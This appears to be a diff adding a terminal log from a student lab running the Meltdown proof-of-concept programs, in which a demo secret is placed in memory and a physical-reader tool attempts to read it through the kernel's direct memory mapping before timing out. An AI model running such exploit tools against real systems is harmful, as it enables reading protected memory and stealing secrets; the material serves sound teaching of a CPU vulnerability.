@@ -1,0 +1,12 @@
+student@xenial-vm:~/meltdown$ sudo ./secret &
+[+] Secret: Please wait while we steal your secrets...
+[+] Physical address of secret: 0x95fbf908
+[+] Exit with Ctrl+C if you are done reading the secret
+student@xenial-vm:~/meltdown$ timeout 60 taskset 0x1 ./physical_reader 0x95fbf908 0xffff880000000000
+[+] Physical address       : 0x95fbf908
+[+] Physical offset        : 0xffff880000000000
+[+] Reading virtual address: 0xffff880095fbf908
+
+55555
+[exit status 124; 124 means stopped by timeout]
+
